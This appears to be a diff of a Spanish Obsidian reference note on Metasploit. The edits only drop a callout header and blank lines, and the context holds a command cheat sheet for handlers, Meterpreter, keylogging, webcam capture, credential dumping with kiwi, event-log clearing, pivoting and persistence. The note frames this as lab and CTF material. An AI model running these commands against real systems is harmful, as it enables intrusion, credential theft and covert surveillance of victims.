@@ -11,8 +11,7 @@ tags:
 
 # Metasploit - matriz de referencia
 
-> [!info] Referencia pura, no un zettel
-> Manejar `msfconsole` de punta a punta: consola, base de datos, módulos, payloads, sesiones, Meterpreter, post-explotación, pivoting y persistencia. Qué es la herramienta y **cuándo NO usarla**, en [[metasploit]]; generar el payload, en [[msfvenom - matriz de referencia]].
+Manejar `msfconsole` de punta a punta: consola, base de datos, módulos, payloads, sesiones, Meterpreter, post-explotación, pivoting y persistencia. Qué es la herramienta y **cuándo NO usarla**, en [[metasploit]]; generar el payload, en [[msfvenom - matriz de referencia]].
 
 > [!warning] Fuertemente firmada
 > Payloads y encoders default los levanta cualquier EDR (ver [[metasploit]] § Estado). Esto es laboratorio/CTF/demostración; en engagement con EDR real, o se evade en serio o se usa otra cosa.
@@ -33,7 +32,6 @@ tags:
 | Persistir el estado/opciones | `save` |
 | Jobs (handlers y servicios) | `jobs -l` · matar: `jobs -k ID` · `jobs -K` (todos) |
 | Globales entre módulos | `setg KEY val` · `unsetg KEY` · `get KEY` |
-
 
 ## Base de datos y workspaces
 
@@ -79,7 +77,6 @@ Fijate el **rank** del módulo (`excellent` > `great` > … > `low`): los de ran
 | `THREADS` | paralelismo en módulos auxiliary/scanner |
 | `AutoRunScript` | script/post a correr apenas abre la sesión |
 
-
 ## Payloads y handler
 Staged vs stageless, formatos y encoders → [[msfvenom - matriz de referencia]]. Dos formas de atrapar la sesión de un binario externo:
 ```sh
@@ -103,7 +100,6 @@ msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter
 | Correr un post en todas | `sessions -s checkvm` |
 | Matar | `sessions -k N` · todas: `sessions -K` |
 
-
 ## Meterpreter — núcleo
 
 | Tarea | Comando |
@@ -115,7 +111,6 @@ msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter
 | Migrar de proceso | `migrate PID` · `migrate -N explorer.exe` |
 | Limpiar logs de eventos (Windows) | `clearev` |
 | Salir de la sesión | `exit` (`-y` sin confirmar) |
-
 
 ## Meterpreter — sistema y tokens
 
@@ -141,7 +136,6 @@ msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter
 | Buscar archivos | `search -f *.kdbx` · `search -d C:\\Users -f *.txt` |
 | Integridad | `checksum sha1 archivo` |
 
-
 ## Meterpreter — red
 
 | Tarea | Comando |
@@ -151,7 +145,6 @@ msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter
 | Proxy del objetivo | `getproxy` |
 | Resolver nombres por la sesión | `resolve host.interno` |
 
-
 ## Meterpreter — captura
 
 | Tarea | Comando |
@@ -159,7 +152,6 @@ msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter
 | Pantalla | `screenshot` · en vivo: `screenshare` |
 | Teclado | `keyscan_start` → `keyscan_dump` → `keyscan_stop` |
 | Cámara / micrófono | `webcam_snap` · `record_mic -d 10` |
-
 
 ## Meterpreter — extensiones
 
@@ -183,7 +175,6 @@ kiwi y `lsa_dump_*` **requieren SYSTEM** (correr `getsystem`/`steal_token` antes
 | Credenciales guardadas (navegador, apps) | `post/windows/gather/credentials/...` |
 | Enumeración de Linux | `post/linux/gather/...` |
 | Correr un post | `set SESSION N` · `run` |
-
 
 ## Pivoting por la sesión
 Metasploit enruta tráfico de otros módulos **a través** de una sesión — cubre en parte el hueco de pivoting del vault ([[MOC - Movimiento lateral]]).
@@ -209,7 +200,6 @@ Con el SOCKS arriba, `proxychains nmap`/`crackmapexec` contra la red interna sal
 | Servicio | `post/windows/manage/sshkey_persistence` (Linux) · servicios en Windows vía módulo |
 | Tarea programada / registro | módulos `post/windows/manage/...` |
 
-
 ## Resource scripts
 
 | Tarea | Comando |
@@ -218,7 +208,6 @@ Con el SOCKS arriba, `proxychains nmap`/`crackmapexec` contra la red interna sal
 | Grabar lo tipeado | `makerc script.rc` |
 | Encadenar sin interactivo | `msfconsole -q -x "use ...; set ...; run; exit"` |
 | Auto-correr post al abrir sesión | `set AutoRunScript post/windows/manage/migrate` |
-
 
 ## Errores / notas
 
